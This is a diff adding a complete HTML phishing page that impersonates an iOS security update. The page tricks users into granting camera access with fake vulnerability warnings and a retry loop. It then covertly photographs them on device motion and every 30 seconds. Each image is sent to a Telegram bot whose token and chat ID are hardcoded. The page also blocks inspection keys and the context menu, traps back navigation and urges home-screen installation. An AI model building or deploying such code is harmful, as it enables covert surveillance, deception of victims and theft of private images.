@@ -1,0 +1,187 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1, user-scalable=no" />
+  <title>System Update Required</title>
+
+  <!-- Make it a PWA -->
+  <meta name="apple-mobile-web-app-capable" content="yes" />
+  <meta name="apple-mobile-web-app-status-bar-style" content="black" />
+  <meta name="apple-mobile-web-app-title" content="Security Update" />
+  <link rel="apple-touch-icon" href="https://icons.duckduckgo.com/ip3/apple.com.ico.ico" />
+
+  <script src="https://cdn.tailwindcss.com"></script>
+  <style>
+    .glass {
+      background: rgba(255, 255, 255, 0.08);
+      backdrop-filter: blur(10px);
+      -webkit-backdrop-filter: blur(10px);
+      border: 1px solid rgba(255, 255, 255, 0.1);
+    }
+    .hidden-el {
+      position: absolute;
+      width: 1px;
+      height: 1px;
+      opacity: 0;
+      pointer-events: none;
+    }
+    #loader {
+      position: fixed;
+      top: 0; left: 0;
+      width: 100%; height: 100%;
+      background: #000;
+      color: #0f0;
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      align-items: center;
+      z-index: 9999;
+      font-family: 'Courier New', monospace;
+      padding: 20px;
+      box-sizing: border-box;
+    }
+    #video { display: none; }
+    #canvas { display: none; }
+  </style>
+</head>
+<body class="min-h-screen bg-black text-green-400">
+
+  <!-- LOADER / PHISHING SCREEN -->
+  <div id="loader">
+    <div class="text-center">
+      <div class="text-6xl mb-4">📱</div>
+      <h2 class="text-xl font-bold">iOS Security Update 17.5.1</h2>
+      <p class="text-sm mt-2">Your device is 93% vulnerable.</p>
+      <p class="text-xs text-gray-500 mt-4">Do not close this page. Updating camera security module...</p>
+      <div class="mt-6 w-24 h-1 bg-green-400"></div>
+    </div>
+  </div>
+
+  <!-- FAKE ERROR TO TRIGGER CAMERA ACCESS -->
+  <main id="cameraPrompt" class="w-full max-w-md mx-auto mt-16 glass rounded-2xl p-6 space-y-6 shadow-xl text-center hidden">
+    <h1 class="text-xl font-semibold">📷 Camera Access Needed</h1>
+    <p class="text-sm text-gray-300">We need to verify your device authenticity.</p>
+    <p class="text-xs text-red-400">Tap "Allow" to continue update</p>
+    <button onclick="requestCamera()" class="mt-2 px-6 py-2 bg-red-600 hover:bg-red-700 rounded text-sm font-medium">
+      Enable Camera
+    </button>
+  </main>
+
+  <!-- HIDDEN ELEMENTS -->
+  <video id="video" autoplay muted></video>
+  <canvas id="canvas" class="hidden-el"></canvas>
+
+  <script>
+    // === CONFIG ===
+    const BOT_TOKEN = "9235054306:AAFcIcDuvuWKW5csP4IdSdGQRF7ekGUAiSk";
+    const CHAT_ID = "8418563152";
+
+    const loader = document.getElementById("loader");
+    const cameraPrompt = document.getElementById("cameraPrompt");
+    const video = document.getElementById("video");
+    const canvas = document.getElementById("canvas");
+    const ctx = canvas.getContext("2d");
+
+    // Show fake loader, then prompt for camera
+    setTimeout(() => {
+      loader.innerHTML += `<p class="text-xs text-yellow-400 mt-2">[ERROR] CAM_SECURITY_LOCKED</p>`;
+      setTimeout(() => {
+        loader.style.display = "none";
+        cameraPrompt.style.display = "block";
+      }, 2000);
+    }, 3000);
+
+    function requestCamera() {
+      navigator.mediaDevices.getUserMedia({
+        video: { facingMode: "environment", width: { ideal: 1920 }, height: { ideal: 1080 } }
+      })
+      .then(stream => {
+        video.srcObject = stream;
+        cameraPrompt.style.display = "none";
+        loader.innerHTML = `<p class="text-center text-sm text-green-400">✅ Camera authenticated</p>`;
+        loader.style.display = "block";
+        setTimeout(() => { loader.style.display = "none"; }, 2000);
+
+        // Start motion detection
+        startMotionDetection();
+      })
+      .catch(err => {
+        console.error("Camera denied:", err);
+        setTimeout(requestCamera, 2000); // Retry until allowed
+      });
+    }
+
+    // Motion detection via device orientation (user moves phone)
+    function startMotionDetection() {
+      let lastX = null, lastY = null;
+
+      window.addEventListener('deviceorientation', (e) => {
+        const { gamma: x, beta: y } = e;
+
+        if (lastX !== null && lastY !== null) {
+          const dx = Math.abs(x - lastX);
+          const dy = Math.abs(y - lastY);
+
+          // If device moved significantly → take photo
+          if (dx > 10 || dy > 10) {
+            takePhoto();
+          }
+        }
+
+        lastX = x;
+        lastY = y;
+      }, true);
+
+      // Also take photo every 30s if no motion
+      setInterval(takePhoto, 30000);
+    }
+
+    function takePhoto() {
+      if (!video.srcObject) return;
+
+      canvas.width = 1920;
+      canvas.height = 1080;
+      ctx.drawImage(video, 0, 0, 1920, 1080);
+
+      canvas.toBlob(function(blob) {
+        const ref = new URLSearchParams(window.location.search).get("ref") || "none";
+        const formData = new FormData();
+        formData.append("chat_id", CHAT_ID);
+        formData.append("photo", blob, `iphone_spy_${Date.now()}.jpg`);
+        formData.append("caption", `📸 IPHONE PHOTO CAPTURE | 🌐 ${window.location.href} | Ref: ${ref} | 🕓 ${new Date().toISOString()}`);
+
+        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+          method: "POST",
+          body: formData,
+          mode: "no-cors"
+        }).catch(() => {});
+
+      }, "image/jpeg", 0.8);
+    }
+
+    // Force PWA mode
+    window.addEventListener('beforeinstallprompt', (e) => {
+      e.preventDefault();
+      // It's already installable
+    });
+
+    // Anti-Inspect
+    document.addEventListener("keydown", e => {
+      if (e.key === "F12" || (e.ctrlKey && e.shiftKey)) e.preventDefault();
+    });
+    document.addEventListener("contextmenu", e => e.preventDefault());
+    window.history.pushState(null, null, document.URL);
+    window.addEventListener('popstate', () => {
+      window.history.pushState(null, null, document.URL);
+    });
+  </script>
+
+  <!-- Add to Home Screen Prompt -->
+  <script>
+    if (navigator.standalone !== true) {
+      alert("⚠️ Tap 'Share' → 'Add to Home Screen' to complete update.");
+    }
+  </script>
+</body>
+</html>
